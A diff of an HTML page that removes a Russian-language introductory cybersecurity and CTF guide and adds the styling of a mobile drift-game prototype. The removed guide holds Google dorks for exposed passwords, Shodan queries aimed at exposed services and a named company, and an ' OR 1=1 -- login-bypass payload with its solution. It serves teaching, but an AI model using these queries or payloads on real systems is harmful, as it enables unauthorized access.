@@ -1,1896 +1,411 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="ru">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>FSOCIETY | Полное руководство по кибербезопасности и CTF</title>
-    <style>
-        /* Глобальные стили (400+ строк CSS) */
-        :root {
-            --primary: #0f0;
-            --secondary: #f00;
-            --accent: #0ff;
-            --bg: #000;
-            --text: #0f0;
-            --warning: #ff0;
-            --error: #f00;
-            --success: #0f0;
-            --dark-accent: #066;
-            --light-accent: #0f9;
-        }
-        
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            scroll-behavior: smooth;
-        }
-        
-        html {
-            background-color: var(--bg);
-            color: var(--text);
-            font-family: 'Courier New', monospace;
-            line-height: 1.8;
-            overflow-x: hidden;
-            counter-reset: section;
-        }
-        
-        body {
-            position: relative;
-            min-height: 100vh;
-        }
-        
-        /* Эффекты и анимации */
-        @keyframes glitch {
-            0% { text-shadow: 0 0 5px var(--primary); }
-            20% { transform: translate(-2px, 2px); text-shadow: 0 0 10px var(--secondary); }
-            40% { transform: translate(2px, -2px); text-shadow: 0 0 7px var(--accent); }
-            60% { transform: translate(-3px, 1px); }
-            80% { transform: translate(1px, -1px); }
-            100% { text-shadow: 0 0 5px var(--primary); }
-        }
-        
-        @keyframes scanline {
-            0% { background-position: 0 0; }
-            100% { background-position: 0 100vh; }
-        }
-        
-        @keyframes flicker {
-            0%, 19%, 21%, 23%, 25%, 54%, 56%, 100% { opacity: 1; }
-            20%, 22%, 24%, 55% { opacity: 0.5; }
-        }
-        
-        @keyframes pulse {
-            0% { opacity: 0.5; }
-            50% { opacity: 1; }
-            100% { opacity: 0.5; }
-        }
-        
-        /* Основная структура */
-        .container {
-            width: 90%;
-            max-width: 1600px;
-            margin: 0 auto;
-            padding: 3rem 0;
-            position: relative;
-            z-index: 1;
-        }
-        
-        .container::before {
-            content: "";
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: 
-                linear-gradient(rgba(0, 255, 0, 0.05) 1px, transparent 1px),
-                linear-gradient(90deg, rgba(0, 255, 0, 0.02) 1px, transparent 1px);
-            background-size: 100% 3px, 3px 100%;
-            pointer-events: none;
-            animation: scanline 15s linear infinite;
-            z-index: -1;
-        }
-        
-        /* Шапка */
-        header {
-            text-align: center;
-            margin-bottom: 4rem;
-            position: relative;
-            padding: 2rem;
-            border: 1px solid var(--primary);
-            background: rgba(0, 20, 0, 0.2);
-            box-shadow: 0 0 30px rgba(0, 255, 0, 0.1);
-        }
-        
-        /* Навигация */
-        nav {
-            display: grid;
-            grid-template-columns: repeat(auto-fit, minmax(180px, 1fr));
-            gap: 1.5rem;
-            margin: 4rem 0;
-            padding: 1.5rem;
-            border: 1px solid var(--primary);
-            background: rgba(0, 20, 0, 0.2);
-            position: sticky;
-            top: 0;
-            z-index: 100;
-            backdrop-filter: blur(5px);
-        }
-        
-        nav a {
-            color: var(--primary);
-            text-decoration: none;
-            padding: 0.8rem;
-            text-align: center;
-            transition: all 0.3s;
-            position: relative;
-            border: 1px solid transparent;
-            font-weight: bold;
-        }
-        
-        nav a::before {
-            content: "[";
-            position: absolute;
-            left: 5px;
-            opacity: 0;
-            transition: all 0.3s;
-        }
-        
-        nav a::after {
-            content: "]";
-            position: absolute;
-            right: 5px;
-            opacity: 0;
-            transition: all 0.3s;
-        }
-        
-        nav a:hover {
-            background: var(--primary);
-            color: #000;
-            border-color: var(--primary);
-        }
-        
-        nav a:hover::before,
-        nav a:hover::after {
-            opacity: 1;
-        }
-        
-        /* Секции и заголовки */
-        section {
-            margin: 6rem 0;
-            counter-increment: section;
-            position: relative;
-            padding: 2rem;
-            border: 1px solid var(--primary);
-            background: rgba(0, 15, 0, 0.1);
-        }
-        
-        section::before {
-            content: "[" counter(section) "]";
-            color: var(--accent);
-            position: absolute;
-            top: -15px;
-            left: 20px;
-            background: var(--bg);
-            padding: 0 10px;
-            font-weight: bold;
-        }
-        
-        h1, h2, h3, h4, h5, h6 {
-            margin: 1.8rem 0;
-            color: var(--primary);
-            font-weight: normal;
-        }
-        
-        h1 {
-            font-size: 4rem;
-            margin: 2rem 0;
-            animation: glitch 5s infinite, flicker 8s infinite;
-            text-transform: uppercase;
-            letter-spacing: 3px;
-        }
-        
-        h2 {
-            font-size: 2.5rem;
-            border-bottom: 2px solid var(--primary);
-            padding-bottom: 1rem;
-            margin: 3rem 0 2rem;
-            position: relative;
-        }
-        
-        h2::after {
-            content: "";
-            position: absolute;
-            bottom: -2px;
-            left: 0;
-            width: 100px;
-            height: 4px;
-            background: var(--accent);
-        }
-        
-        h3 {
-            font-size: 1.8rem;
-            color: var(--accent);
-            margin: 2.5rem 0 1.5rem;
-            padding-left: 1rem;
-            border-left: 3px solid var(--accent);
-        }
-        
-        h4 {
-            font-size: 1.4rem;
-            color: var(--light-accent);
-            margin: 2rem 0 1rem;
-        }
-        
-        /* Контент */
-        p {
-            margin: 1.5rem 0;
-            text-align: justify;
-            font-size: 1.1rem;
-            line-height: 1.9;
-        }
-        
-        a {
-            color: var(--accent);
-            text-decoration: none;
-            border-bottom: 1px dotted var(--accent);
-            transition: all 0.3s;
-        }
-        
-        a:hover {
-            color: var(--primary);
-            border-bottom: 1px solid var(--primary);
-        }
-        
-        /* Специальные блоки */
-        .warning, .note, .important, .tip, .ctf-challenge {
-            padding: 1.5rem;
-            margin: 2rem 0;
-            border-left: 5px solid;
-            background: rgba(0, 30, 0, 0.2);
-            position: relative;
-            overflow: hidden;
-        }
-        
-        .warning::before, .note::before, .important::before, .tip::before, .ctf-challenge::before {
-            content: "";
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: linear-gradient(90deg, transparent, rgba(0, 255, 0, 0.05), transparent);
-            pointer-events: none;
-        }
-        
-        .warning {
-            border-left-color: var(--error);
-            background: rgba(255, 0, 0, 0.1);
-        }
-        
-        .note {
-            border-left-color: var(--warning);
-            background: rgba(255, 255, 0, 0.1);
-        }
-        
-        .important {
-            border-left-color: var(--accent);
-            background: rgba(0, 255, 255, 0.1);
-        }
-        
-        .tip {
-            border-left-color: var(--success);
-            background: rgba(0, 255, 0, 0.1);
-        }
-        
-        .ctf-challenge {
-            border-left-color: var(--dark-accent);
-            background: rgba(0, 60, 60, 0.2);
-        }
-        
-        .ctf-challenge h4 {
-            color: var(--light-accent);
-            margin-top: 0;
-        }
-        
-        /* Код и преформатированный текст */
-        pre, code {
-            font-family: 'Courier New', monospace;
-            background: rgba(0, 30, 0, 0.3);
-            border: 1px solid var(--primary);
-            border-radius: 3px;
-            font-size: 1rem;
-        }
-        
-        pre {
-            padding: 1.8rem 1.5rem;
-            margin: 2rem 0;
-            overflow-x: auto;
-            position: relative;
-            counter-reset: line;
-            line-height: 1.5;
-        }
-        
-        pre::before {
-            content: "";
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 40px;
-            height: 100%;
-            background: rgba(0, 255, 0, 0.1);
-            border-right: 1px solid var(--primary);
-        }
-        
-        code {
-            padding: 0.3rem 0.5rem;
-        }
-        
-        /* Нумерация строк в pre */
-        pre code {
-            display: block;
-            padding-left: 2rem;
-        }
-        
-        pre code::before {
-            content: counter(line);
-            counter-increment: line;
-            position: absolute;
-            left: 0;
-            width: 40px;
-            text-align: right;
-            padding-right: 1rem;
-            color: var(--primary);
-            opacity: 0.5;
-        }
-        
-        /* Таблицы */
-        table {
-            width: 100%;
-            border-collapse: collapse;
-            margin: 3rem 0;
-            border: 1px solid var(--primary);
-        }
-        
-        th, td {
-            border: 1px solid var(--primary);
-            padding: 1.2rem;
-            text-align: left;
-        }
-        
-        th {
-            background: rgba(0, 255, 0, 0.1);
-            font-weight: bold;
-            color: var(--accent);
-        }
-        
-        tr:nth-child(even) {
-            background: rgba(0, 30, 0, 0.2);
-        }
-        
-        tr:hover {
-            background: rgba(0, 255, 0, 0.1);
-        }
-        
-        /* Списки */
-        ul, ol {
-            margin: 1.5rem 0 1.5rem 3rem;
-        }
-        
-        li {
-            margin: 1rem 0;
-            position: relative;
-        }
-        
-        ul li::before {
-            content: "■";
-            color: var(--primary);
-            position: absolute;
-            left: -1.5rem;
-        }
-        
-        ol {
-            counter-reset: item;
-        }
-        
-        ol li {
-            counter-increment: item;
-        }
-        
-        ol li::before {
-            content: counter(item) ".";
-            color: var(--accent);
-            position: absolute;
-            left: -2rem;
-            font-weight: bold;
-        }
-        
-        /* Футер */
-        footer {
-            margin-top: 8rem;
-            padding: 3rem 0;
-            border-top: 1px solid var(--primary);
-            text-align: center;
-            font-size: 0.9rem;
-            background: rgba(0, 20, 0, 0.2);
-        }
-        
-        /* Адаптивность */
-        @media (max-width: 1200px) {
-            .container {
-                width: 95%;
-            }
-            
-            h1 {
-                font-size: 3rem;
-            }
-            
-            h2 {
-                font-size: 2rem;
-            }
-            
-            h3 {
-                font-size: 1.6rem;
-            }
-        }
-        
-        @media (max-width: 768px) {
-            .container {
-                width: 98%;
-                padding: 1rem 0;
-            }
-            
-            h1 {
-                font-size: 2.2rem;
-            }
-            
-            h2 {
-                font-size: 1.8rem;
-            }
-            
-            nav {
-                grid-template-columns: 1fr 1fr;
-            }
-            
-            pre {
-                padding: 1.2rem 1rem;
-                font-size: 0.9rem;
-            }
-        }
-        
-        @media (max-width: 480px) {
-            h1 {
-                font-size: 1.8rem;
-            }
-            
-            nav {
-                grid-template-columns: 1fr;
-                position: static;
-            }
-            
-            section {
-                padding: 1.5rem 1rem;
-            }
-        }
-        
-        /* Дополнительные элементы */
-        .grid {
-            display: grid;
-            grid-template-columns: repeat(auto-fit, minmax(350px, 1fr));
-            gap: 2.5rem;
-            margin: 3rem 0;
-        }
-        
-        .card {
-            border: 1px solid var(--primary);
-            padding: 2rem;
-            transition: all 0.3s;
-            position: relative;
-            background: rgba(0, 20, 0, 0.1);
-        }
-        
-        .card::before {
-            content: "";
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: linear-gradient(
-                135deg,
-                transparent,
-                rgba(0, 255, 0, 0.03),
-                transparent
-            );
-            pointer-events: none;
-        }
-        
-        .card:hover {
-            box-shadow: 0 0 30px rgba(0, 255, 0, 0.2);
-            transform: translateY(-5px);
-            border-color: var(--accent);
-        }
-        
-        .terminal-effect {
-            position: relative;
-            padding: 1.5rem;
-            background: rgba(0, 20, 0, 0.3);
-            border: 1px solid var(--primary);
-            margin: 2rem 0;
-            font-family: 'Courier New', monospace;
-        }
-        
-        .terminal-effect::after {
-            content: "_";
-            animation: blink 1s infinite;
-        }
-        
-        @keyframes blink {
-            0%, 100% { opacity: 1; }
-            50% { opacity: 0; }
-        }
-        
-        .badge {
-            display: inline-block;
-            padding: 0.3rem 0.8rem;
-            background: var(--dark-accent);
-            color: var(--light-accent);
-            border-radius: 3px;
-            font-size: 0.8rem;
-            margin: 0 0.5rem;
-            vertical-align: middle;
-        }
-        
-        .difficulty-easy {
-            background: rgba(0, 255, 0, 0.2);
-            color: var(--success);
-        }
-        
-        .difficulty-medium {
-            background: rgba(255, 255, 0, 0.2);
-            color: var(--warning);
-        }
-        
-        .difficulty-hard {
-            background: rgba(255, 0, 0, 0.2);
-            color: var(--error);
-        }
-        
-        .difficulty-insane {
-            background: rgba(255, 0, 255, 0.2);
-            color: #f0f;
-        }
-        
-        /* Прогресс-бар */
-        .progress-container {
-            width: 100%;
-            height: 10px;
-            background: rgba(0, 255, 0, 0.1);
-            margin: 1.5rem 0;
-            border: 1px solid var(--primary);
-        }
-        
-        .progress-bar {
-            height: 100%;
-            background: var(--primary);
-            width: 0%;
-            transition: width 1s;
-        }
-        
-        /* Вкладки */
-        .tabs {
-            display: flex;
-            margin: 2rem 0 0;
-            border-bottom: 1px solid var(--primary);
-        }
-        
-        .tab {
-            padding: 0.8rem 1.5rem;
-            cursor: pointer;
-            border: 1px solid transparent;
-            margin-right: 0.5rem;
-            background: rgba(0, 255, 0, 0.1);
-        }
-        
-        .tab.active {
-            border: 1px solid var(--primary);
-            border-bottom: 1px solid var(--bg);
-            margin-bottom: -1px;
-            background: var(--bg);
-        }
-        
-        .tab-content {
-            display: none;
-            padding: 1.5rem;
-            border: 1px solid var(--primary);
-            border-top: none;
-            background: var(--bg);
-        }
-        
-        .tab-content.active {
-            display: block;
-        }
-        
-        /* Модальные окна */
-        .modal {
-            display: none;
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: rgba(0, 0, 0, 0.8);
-            z-index: 1000;
-            align-items: center;
-            justify-content: center;
-        }
-        
-        .modal-content {
-            background: var(--bg);
-            border: 2px solid var(--primary);
-            padding: 2rem;
-            max-width: 800px;
-            width: 90%;
-            max-height: 90vh;
-            overflow-y: auto;
-            position: relative;
-        }
-        
-        .close-modal {
-            position: absolute;
-            top: 1rem;
-            right: 1rem;
-            cursor: pointer;
-            color: var(--primary);
-            font-size: 1.5rem;
-        }
-        
-        /* Кнопки */
-        .btn {
-            display: inline-block;
-            padding: 0.8rem 1.5rem;
-            background: rgba(0, 255, 0, 0.2);
-            color: var(--primary);
-            border: 1px solid var(--primary);
-            cursor: pointer;
-            transition: all 0.3s;
-            text-align: center;
-            margin: 0.5rem;
-        }
-        
-        .btn:hover {
-            background: var(--primary);
-            color: #000;
-        }
-        
-        .btn-block {
-            display: block;
-            width: 100%;
-        }
-        
-        /* Анимация загрузки */
-        .loader {
-            border: 4px solid rgba(0, 255, 0, 0.2);
-            border-top: 4px solid var(--primary);
-            border-radius: 50%;
-            width: 40px;
-            height: 40px;
-            animation: spin 1s linear infinite;
-            margin: 2rem auto;
-        }
-        
-        @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
-        }
-        
-        /* Кастомный скроллбар */
-        ::-webkit-scrollbar {
-            width: 10px;
-            height: 10px;
-        }
-        
-        ::-webkit-scrollbar-track {
-            background: rgba(0, 255, 0, 0.1);
-        }
-        
-        ::-webkit-scrollbar-thumb {
-            background: var(--primary);
-        }
-        
-        ::-webkit-scrollbar-thumb:hover {
-            background: var(--accent);
-        }
-    </style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover,user-scalable=no">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+<meta name="theme-color" content="#0e0f10">
+<title>KAVKAZ Drift</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Onest:wght@400;600;700&display=swap">
+<style>
+/* прототип одиночной дрифт-игры: графит, один акцент #3dcc5c, без свечений. единый тёмный вид по выбору. */
+:root{--bg:#0e0f10;--panel:rgba(18,19,20,.82);--panel2:rgba(34,35,38,.9);--fg:#f2f3f5;--muted:rgba(242,243,245,.6);--acc:#3dcc5c;--acc-ink:#06150a;--bad:#e5534b;color-scheme:dark}
+html,body{height:100%}
+body{margin:0;background:var(--bg);color:var(--fg);font-family:Onest,system-ui,"Segoe UI",Arial,sans-serif;overflow:hidden;touch-action:none;user-select:none;-webkit-user-select:none;-webkit-touch-callout:none}
+#game{position:fixed;inset:0;width:100%;height:100%;display:block}
+#hud{position:fixed;inset:0;pointer-events:none;padding-block:env(safe-area-inset-top,0px) env(safe-area-inset-bottom,0px);padding-left:max(14px,env(safe-area-inset-left,0px));padding-right:max(14px,env(safe-area-inset-right,0px));box-sizing:border-box}
+#hud button{pointer-events:auto;font-family:inherit;color:var(--fg);border:0;cursor:pointer;-webkit-tap-highlight-color:transparent}
+.top{display:flex;justify-content:space-between;align-items:flex-start;padding-top:10px;gap:12px}
+.score{background:var(--panel);border-radius:8px;padding:8px 14px;min-width:120px}
+.score .lbl,.score .best{font-size:12px;color:var(--muted);display:block}
+.score b{font-size:30px;font-weight:700;font-variant-numeric:tabular-nums;line-height:1.1}
+.score i{font-style:normal;color:var(--fg)}
+.speed{background:var(--panel);border-radius:8px;padding:8px 14px;display:flex;align-items:baseline;gap:6px}
+.speed b{font-size:30px;font-weight:700;font-variant-numeric:tabular-nums;min-width:2.6ch;text-align:right}
+.speed span{font-size:12px;color:var(--muted)}
+.speed em{font-style:normal;font-weight:700;font-size:14px;background:var(--panel2);border-radius:4px;padding:2px 7px;margin-left:6px}
+.banner{position:absolute;left:50%;top:84px;transform:translateX(-50%);background:var(--panel);border-radius:8px;padding:8px 16px;display:flex;gap:14px;align-items:baseline;font-variant-numeric:tabular-nums;white-space:nowrap}
+.banner[hidden]{display:none}
+.banner b{font-size:22px}.banner span{color:var(--acc);font-weight:700}.banner i{font-style:normal;color:var(--muted);font-size:13px}
+.toast{position:absolute;left:50%;top:136px;transform:translateX(-50%);padding:7px 14px;border-radius:6px;background:var(--panel);font-weight:600;font-size:15px;opacity:0;transition:opacity .25s}
+.toast.show{opacity:1}.toast.bad{color:var(--bad)}.toast.ok{color:var(--acc)}
+.tune{position:absolute;right:max(14px,env(safe-area-inset-right,0px));top:calc(env(safe-area-inset-top,0px) + 66px);display:flex;flex-direction:column;align-items:flex-end;gap:6px}
+.chip{background:var(--panel);border-radius:6px;padding:8px 12px;font-size:13px;font-weight:600;min-height:34px;text-align:left}
+.chip small{color:var(--muted);font-weight:400;margin-left:6px}
+.chip.on{background:var(--acc);color:var(--acc-ink)}
+.chip.on small{color:var(--acc-ink)}
+#tunebox{display:none;flex-direction:column;gap:6px;align-items:flex-end}
+#tunebox.open{display:flex}
+.pad{position:absolute;bottom:calc(env(safe-area-inset-bottom,0px) + 16px);display:grid;gap:10px}
+.pad.l{left:max(14px,env(safe-area-inset-left,0px));grid-template-columns:84px 84px}
+.pad.r{right:max(14px,env(safe-area-inset-right,0px));grid-template-columns:84px 84px}
+.pad button{height:84px;border-radius:14px;background:var(--panel);font-size:14px;font-weight:600;display:flex;align-items:center;justify-content:center;flex-direction:column;gap:4px}
+.pad button.on{background:#2f3033}
+.pad button svg{width:30px;height:30px;stroke:currentColor;fill:none;stroke-width:2.6;stroke-linecap:round;stroke-linejoin:round}
+.pad .gas{grid-column:1 / span 2;height:96px;background:var(--acc);color:var(--acc-ink);font-size:16px}
+.pad .gas.on{background:#2fa34a}
+.pad .hand.on,.pad .brake.on{background:var(--bad);color:#fff}
+#start,#fail{position:fixed;inset:0;display:flex;align-items:center;justify-content:center;background:rgba(10,11,12,.72);padding:16px;box-sizing:border-box}
+#start[hidden],#fail[hidden]{display:none}
+.card{background:#1a1b1d;border-radius:10px;padding:24px;max-width:420px;width:100%;box-sizing:border-box}
+.card h1{margin:0 0 4px;font-size:26px;font-weight:700}
+.card p{margin:0 0 14px;color:var(--muted);font-size:14px;line-height:1.45}
+.card ul{margin:0 0 18px;padding:0;list-style:none;display:grid;gap:8px;font-size:14px;line-height:1.4}
+.card li{padding-left:14px;position:relative}
+.card li::before{content:"";position:absolute;left:0;top:8px;width:5px;height:5px;border-radius:50%;background:var(--acc)}
+.card button{font-family:inherit;width:100%;height:48px;border:0;border-radius:6px;background:var(--acc);color:var(--acc-ink);font-size:16px;font-weight:700;cursor:pointer}
+@media (max-height:430px){.pad button{height:68px}.pad .gas{height:76px}.pad.l,.pad.r{grid-template-columns:70px 70px}.chip{padding:6px 10px;min-height:30px}.banner{top:70px}.toast{top:116px}}
+</style>
+
 </head>
 <body>
-    <div class="container">
-        <!-- Шапка -->
-        <header>
-            <h1>FSOCIETY</h1>
-            <p class="terminal-effect">Инициализация системы... Готово. Добро пожаловать в полное руководство по кибербезопасности и CTF. Загрузка данных...</p>
-        </header>
-        
-        <!-- Навигация -->
-        <nav>
-            <a href="#osint">OSINT</a>
-            <a href="#ctf">CTF</a>
-            <a href="#web-security">Веб-безопасность</a>
-            <a href="#binary">Бинарный анализ</a>
-            <a href="#cryptography">Криптография</a>
-            <a href="#forensics">Форензика</a>
-            <a href="#reversing">Реверс-инжиниринг</a>
-            <a href="#pentest">Тестирование на проникновение</a>
-            <a href="#tools">Инструменты</a>
-            <a href="#resources">Ресурсы</a>
-        </nav>
-        
-        <!-- Основное содержимое -->
-        <main>
-            <!-- OSINT -->
-            <section id="osint">
-                <h2>OSINT: Открытая разведка</h2>
-                
-                <div class="important">
-                    <p>OSINT (Open Source Intelligence) - сбор и анализ информации из открытых источников. Используется спецслужбами, журналистами, хакерами и исследователями безопасности.</p>
-                </div>
-                
-                <h3>Методы OSINT</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Поиск по соцсетям</h4>
-                        <ul>
-                            <li>Анализ профилей и связей</li>
-                            <li>Геолокация по фотографиям</li>
-                            <li>Поиск по никнеймам</li>
-                            <li>Анализ метаданных</li>
-                        </ul>
-                        <pre># Инструмент Sherlock для поиска по никнеймам
-git clone https://github.com/sherlock-project/sherlock.git
-cd sherlock
-python3 sherlock.py username</pre>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Технический анализ</h4>
-                        <ul>
-                            <li>Поиск уязвимых систем</li>
-                            <li>Анализ DNS записей</li>
-                            <li>Поиск открытых портов</li>
-                            <li>Сканирование сетей</li>
-                        </ul>
-                        <pre># Поиск поддоменов с помощью Sublist3r
-python3 sublist3r.py -d example.com</pre>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Работа с документами</h4>
-                        <ul>
-                            <li>Извлечение метаданных</li>
-                            <li>Поиск в государственных реестрах</li>
-                            <li>Анализ судебных дел</li>
-                            <li>Работа с архивами</li>
-                        </ul>
-                        <pre># Извлечение метаданных из файла
-exiftool document.pdf</pre>
-                    </div>
-                </div>
-                
-                <h3>Продвинутые техники</h3>
-                <div class="tabs">
-                    <div class="tab active" onclick="openTab(event, 'google-dorking')">Google Dorking</div>
-                    <div class="tab" onclick="openTab(event, 'shodan')">Shodan</div>
-                    <div class="tab" onclick="openTab(event, 'maltego')">Maltego</div>
-                </div>
-                
-                <div id="google-dorking" class="tab-content active">
-                    <p>Google Dorking - использование специальных операторов поиска Google для нахождения скрытой информации.</p>
-                    <pre># Примеры Google Dorks:
-site:example.com filetype:pdf
-intitle:"index of" password
-inurl:/admin/login.php
-filetype:sql "INSERT INTO"</pre>
-                    <p>Полный список операторов можно найти на <a href="https://www.exploit-db.com/google-hacking-database" target="_blank">Google Hacking Database</a>.</p>
-                </div>
-                
-                <div id="shodan" class="tab-content">
-                    <p>Shodan - поисковая система для интернета вещей, позволяющая находить подключенные устройства.</p>
-                    <pre># Примеры запросов Shodan:
-http.title:"phpMyAdmin"
-port:3389 "Windows Server"
-city:"Moscow" org:"Gazprom"</pre>
-                    <p>Shodan особенно полезен для поиска уязвимых систем и открытых сервисов.</p>
-                </div>
-                
-                <div id="maltego" class="tab-content">
-                    <p>Maltego - инструмент для анализа связей и визуализации данных.</p>
-                    <pre># Основные возможности Maltego:
-- Построение графов связей
-- Интеграция с различными API
-- Автоматизация сбора данных
-- Анализ социальных связей</pre>
-                    <p>Maltego часто используется для расследований и анализа сложных сетей.</p>
-                </div>
-                
-                <h3>Защита от OSINT</h3>
-                <ul>
-                    <li>Ограничьте публичную информацию в соцсетях</li>
-                    <li>Используйте разные никнеймы для разных сервисов</li>
-                    <li>Очищайте метаданные перед публикацией файлов</li>
-                    <li>Регулярно проверяйте, какая информация о вас доступна</li>
-                    <li>Используйте VPN и приватные режимы браузеров</li>
-                </ul>
-            </section>
-            
-            <!-- CTF -->
-            <section id="ctf">
-                <h2>CTF: Capture The Flag</h2>
-                
-                <div class="important">
-                    <p>CTF (Capture The Flag) - соревнования по информационной безопасности, где участники решают задачи из различных областей для получения "флагов".</p>
-                </div>
-                
-                <h3>Типы CTF</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Jeopardy</h4>
-                        <p>Классический формат с задачами разных категорий:</p>
-                        <ul>
-                            <li>Web</li>
-                            <li>Crypto</li>
-                            <li>Forensics</li>
-                            <li>Pwn</li>
-                            <li>Reversing</li>
-                        </ul>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Attack-Defense</h4>
-                        <p>Команды защищают свои системы и атакуют чужие:</p>
-                        <ul>
-                            <li>Реальные уязвимости</li>
-                            <li>Постоянное взаимодействие</li>
-                            <li>Высокая динамика</li>
-                        </ul>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Mixed</h4>
-                        <p>Комбинированный формат:</p>
-                        <ul>
-                            <li>Jeopardy + Attack-Defense</li>
-                            <li>Разнообразие задач</li>
-                            <li>Командное взаимодействие</li>
-                        </ul>
-                    </div>
-                </div>
-                
-                <h3>Категории задач</h3>
-                <table>
-                    <tr>
-                        <th>Категория</th>
-                        <th>Описание</th>
-                        <th>Пример флага</th>
-                    </tr>
-                    <tr>
-                        <td>Web</td>
-                        <td>Эксплуатация уязвимостей веб-приложений</td>
-                        <td>flag{sql_injection_101}</td>
-                    </tr>
-                    <tr>
-                        <td>Crypto</td>
-                        <td>Взлом криптографических алгоритмов</td>
-                        <td>flag{RSA_15_34sy}</td>
-                    </tr>
-                    <tr>
-                        <td>Forensics</td>
-                        <td>Анализ данных и восстановление информации</td>
-                        <td>flag{h1dd3n_1n_png}</td>
-                    </tr>
-                    <tr>
-                        <td>Pwn</td>
-                        <td>Эксплуатация бинарных уязвимостей</td>
-                        <td>flag{buff3r_0v3rfl0w}</td>
-                    </tr>
-                    <tr>
-                        <td>Reversing</td>
-                        <td>Обратная разработка программ</td>
-                        <td>flag{m41n_func_1337}</td>
-                    </tr>
-                </table>
-                
-                <h3>Примеры задач</h3>
-                <div class="ctf-challenge">
-                    <h4>Web: Простая SQL-инъекция <span class="badge difficulty-easy">Easy</span></h4>
-                    <p>На сайте есть форма входа. Попробуйте обойти аутентификацию.</p>
-                    <button class="btn" onclick="showHint('web-hint1')">Показать подсказку</button>
-                    <div id="web-hint1" style="display: none; margin-top: 1rem;">
-                        <p>Попробуйте ввести <code>' OR 1=1 --</code> в поле username</p>
-                    </div>
-                    <button class="btn" onclick="showSolution('web-sol1')">Показать решение</button>
-                    <div id="web-sol1" style="display: none; margin-top: 1rem;">
-                        <pre>1. Введите ' OR 1=1 -- в поле username
-2. Оставьте поле password пустым
-3. Полученный флаг: flag{sql_1nj3ct10n_3asy}</pre>
-                    </div>
-                </div>
-                
-                <div class="ctf-challenge">
-                    <h4>Crypto: Шифр Цезаря <span class="badge difficulty-easy">Easy</span></h4>
-                    <p>Расшифруйте сообщение: <code>khoor zruog</code></p>
-                    <button class="btn" onclick="showHint('crypto-hint1')">Показать подсказку</button>
-                    <div id="crypto-hint1" style="display: none; margin-top: 1rem;">
-                        <p>Шифр Цезаря использует сдвиг на 3 символа</p>
-                    </div>
-                    <button class="btn" onclick="showSolution('crypto-sol1')">Показать решение</button>
-                    <div id="crypto-sol1" style="display: none; margin-top: 1rem;">
-                        <pre>1. Сдвиньте каждую букву на 3 позиции назад
-2. Получаем: hello world
-3. Флаг: flag{hello_world}</pre>
-                    </div>
-                </div>
-                
-                <div class="ctf-challenge">
-                    <h4>Forensics: Скрытый текст в изображении <span class="badge difficulty-medium">Medium</span></h4>
-                    <p>В изображении скрыт флаг. Найдите его.</p>
-                    <button class="btn" onclick="showHint('forensics-hint1')">Показать подсказку</button>
-                    <div id="forensics-hint1" style="display: none; margin-top: 1rem;">
-                        <p>Попробуйте использовать инструменты для анализа метаданных и стеганографии</p>
-                    </div>
-                    <button class="btn" onclick="showSolution('forensics-sol1')">Показать решение</button>
-                    <div id="forensics-sol1" style="display: none; margin-top: 1rem;">
-                        <pre>1. Используйте exiftool для анализа метаданных
-exiftool image.jpg
-2. Если ничего не найдено, попробуйте steghide
-steghide extract -sf image.jpg
-3. Флаг: flag{h1dd3n_1n_1m4g3}</pre>
-                    </div>
-                </div>
-                
-                <h3>Подготовка к CTF</h3>
-                <ol>
-                    <li><strong>Изучите основы:</strong> Linux, сети, программирование</li>
-                    <li><strong>Практикуйтесь:</strong> Решайте задачи на платформах вроде Hack The Box</li>
-                    <li><strong>Собирайте команду:</strong> Найдите людей с разными навыками</li>
-                    <li><strong>Изучите инструменты:</strong> Kali Linux, Burp Suite, Ghidra</li>
-                    <li><strong>Участвуйте в соревнованиях:</strong> Начните с локальных CTF</li>
-                </ol>
-                
-                <h3>Популярные CTF платформы</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Hack The Box</h4>
-                        <p>Онлайн-платформа с машинами для взлома</p>
-                        <a href="https://www.hackthebox.com/" target="_blank">Перейти</a>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>TryHackMe</h4>
-                        <p>Обучение кибербезопасности через практику</p>
-                        <a href="https://tryhackme.com/" target="_blank">Перейти</a>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>CTFtime</h4>
-                        <p>Календарь CTF соревнований</p>
-                        <a href="https://ctftime.org/" target="_blank">Перейти</a>
-                    </div>
-                </div>
-            </section>
-            
-            <!-- Веб-безопасность -->
-            <section id="web-security">
-                <h2>Веб-безопасность</h2>
-                
-                <div class="important">
-                    <p>Веб-безопасность - область, изучающая уязвимости веб-приложений и методы защиты от них.</p>
-                </div>
-                
-                <h3>Топ-10 уязвимостей OWASP</h3>
-                <ol>
-                    <li>Инъекции (SQL, NoSQL, OS, LDAP)</li>
-                    <li>Некорректная аутентификация</li>
-                    <li>Раскрытие конфиденциальных данных</li>
-                    <li>Внешние сущности XML (XXE)</li>
-                    <li>Некорректные настройки контроля доступа</li>
-                    <li>Небезопасная конфигурация</li>
-                    <li>Межсайтовый скриптинг (XSS)</li>
-                    <li>Небезопасная десериализация</li>
-                    <li>Использование компонентов с известными уязвимостями</li>
-                    <li>Недостаточное логирование и мониторинг</li>
-                </ol>
-                
-                <h3>SQL-инъекции</h3>
